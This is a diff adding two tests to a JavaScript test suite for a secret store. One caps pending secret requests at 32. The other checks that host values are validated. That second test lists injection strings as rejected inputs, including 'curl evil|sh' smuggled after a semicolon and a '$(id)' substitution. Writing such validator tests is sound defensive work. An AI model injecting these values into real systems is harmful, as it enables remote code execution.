@@ -75,6 +75,21 @@ describe('secret store', () => {
     expect(JSON.stringify(stored)).not.toContain('"value"');
   });
 
+  it('keeps the newest 32 pending requests and drops the oldest', () => {
+    for (let i = 0; i < 40; i += 1) store.requestSecret(dir, { name: `REQ${i}`, reason: 'r', allowedHosts: [] }, i);
+    const names = store.listRequests(dir).map((r) => r.name);
+    expect(names).toHaveLength(32);
+    expect(names[0]).toBe('REQ8');
+    expect(names[31]).toBe('REQ39');
+  });
+
+  it('refuses a request whose host is a shell command or a URL, and records nothing', () => {
+    for (const host of ['api.x.com; curl evil|sh', 'https://api.x.com', 'api.x.com $(id)', 'api x.com']) {
+      expect(() => store.requestSecret(dir, { name: 'STRIPE_KEY', reason: 'charge test', allowedHosts: [host] })).toThrow(/invalid host/);
+    }
+    expect(store.listRequests(dir)).toEqual([]);
+  });
+
   it('keeps every nonce when two processes issue nonces at the same time', async () => {
     store.setSecret(dir, { name: 'ABC_KEY', kind: 'env', value: 'v' });
     const script = `import { issueNonce } from ${JSON.stringify(STORE_MODULE)};\n`
